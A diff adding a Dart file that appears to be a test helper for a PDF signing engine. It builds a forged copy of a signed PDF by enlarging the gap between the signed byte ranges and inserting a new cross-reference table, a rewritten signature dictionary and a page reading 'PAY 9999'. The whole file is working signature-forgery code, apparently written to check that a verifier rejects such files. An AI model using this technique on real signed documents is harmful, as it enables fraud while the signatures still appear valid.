@@ -1,0 +1,122 @@
+// A forged copy of a file the engine signed, made without the signing key.
+//
+// The two signed ranges keep their bytes, so the digest still matches. The gap
+// between them grows, and the grown gap holds a cross-reference table at the
+// offset the signed `startxref` names, a second signature dictionary with a
+// /ByteRange that states the new gap, and a page that shows other text.
+
+import 'dart:convert';
+import 'dart:typed_data';
+
+/// The text the forged page shows.
+const forgedText = 'PAY 9999';
+
+/// [signed] with its newest signature wrapped around forged objects.
+///
+/// [keepContents] leaves the signature's own `/Contents` string at the start
+/// of the gap. [moved] counts signed bytes moved from the second range to the
+/// first (negative: from the first to the second), so the gap starts that far
+/// off its `<`. [prefix] puts a second header before the signed bytes, so the
+/// first range starts past byte 0.
+Uint8List forgeSignature(
+  Uint8List signed, {
+  bool keepContents = true,
+  int moved = 0,
+  bool prefix = false,
+}) {
+  final file = latin1.decode(signed);
+  final range = RegExp(
+    r'/ByteRange \[\s*0\s+(\d+)\s+(\d+)\s+\d+\s*\]',
+  ).allMatches(file).last;
+  final gapStart = int.parse(range[1]!);
+  final gapEnd = int.parse(range[2]!);
+  final contents = file.substring(gapStart, gapEnd);
+  final table = int.parse(
+    RegExp(r'startxref\s+(\d+)').allMatches(file).last[1]!,
+  );
+
+  final head = prefix ? '%PDF-1.7\n' : '';
+  final firstRange = moved >= 0
+      ? file.substring(0, gapStart) + file.substring(gapEnd, gapEnd + moved)
+      : file.substring(0, gapStart + moved);
+  final secondRange = moved >= 0
+      ? file.substring(gapEnd + moved)
+      : file.substring(gapStart + moved, gapStart) + file.substring(gapEnd);
+  final start = head.length + firstRange.length;
+
+  // The newest definition of each object, where it sits in the forged file.
+  final bodies = <int, String>{};
+  final offsets = <int, int>{};
+  for (final m in RegExp(
+    r'(?<=\n)(\d+) 0 obj\s([\s\S]*?)\sendobj',
+  ).allMatches(file)) {
+    final id = int.parse(m[1]!);
+    bodies[id] = m[2]!.trim();
+    offsets[id] = m.start;
+  }
+  final signatureId = bodies.keys.lastWhere(
+    (id) => bodies[id]!.contains('/ByteRange'),
+  );
+  final pageId = bodies.keys.firstWhere(
+    (id) => RegExp(r'/Type\s*/Page(?![a-zA-Z])').hasMatch(bodies[id]!),
+  );
+  final textId = bodies.keys.reduce((a, b) => a > b ? a : b) + 1;
+  final size = textId + 1;
+
+  final stream = 'BT /F1 48 Tf 72 700 Td ($forgedText) Tj ET';
+  final page = bodies[pageId]!;
+  String forged(int secondStart) {
+    final ranges = [
+      head.length,
+      firstRange.length,
+      secondStart,
+      secondRange.length,
+    ].map((v) => '$v'.padLeft(10)).join(' ');
+    final objects = {
+      signatureId:
+          '<< /Type /Sig /Filter /Adobe.PPKLite '
+          '/SubFilter /adbe.pkcs7.detached /ByteRange [$ranges] '
+          '/Contents $contents /M (D:20260101000000Z) >>',
+      pageId:
+          '${page.substring(0, page.lastIndexOf('>>'))} /Contents $textId 0 R '
+          '/Resources << /Font << /F1 << /Type /Font /Subtype /Type1 '
+          '/BaseFont /Helvetica >> >> >> >>',
+      textId: '<< /Length ${stream.length} >>\nstream\n$stream\nendstream',
+    };
+    final written = {
+      for (final e in objects.entries)
+        e.key: '${e.key} 0 obj\n${e.value}\nendobj\n',
+    };
+
+    String entry(int offset) => '${'$offset'.padLeft(10, '0')} 00000 n \n';
+    final trailer = 'trailer\n<< /Size $size /Root 1 0 R >>\n';
+    final xrefHead = 'xref\n0 $size\n0000000000 65535 f \n';
+    var next = table + xrefHead.length + 20 * (size - 1) + trailer.length;
+    final at = <int, int>{};
+    for (final e in written.entries) {
+      at[e.key] = next;
+      next += e.value.length;
+    }
+    final xref = StringBuffer(xrefHead);
+    for (var id = 1; id < size; id++) {
+      final old = offsets[id];
+      final offset =
+          at[id] ??
+          (old == null
+              ? null
+              : old < gapStart + (moved < 0 ? moved : 0)
+              ? old + head.length
+              : old - gapEnd + secondStart - moved);
+      xref.write(offset == null ? '0000000000 00000 f \n' : entry(offset));
+    }
+
+    final kept = keepContents && moved == 0 ? contents : '';
+    final gap =
+        '$kept${' ' * (table - start - kept.length)}'
+        '$xref$trailer${written.values.join()}';
+    return gap;
+  }
+
+  final gap = forged(start + forged(0).length);
+  return latin1.encode('$head$firstRange$gap$secondRange');
+}
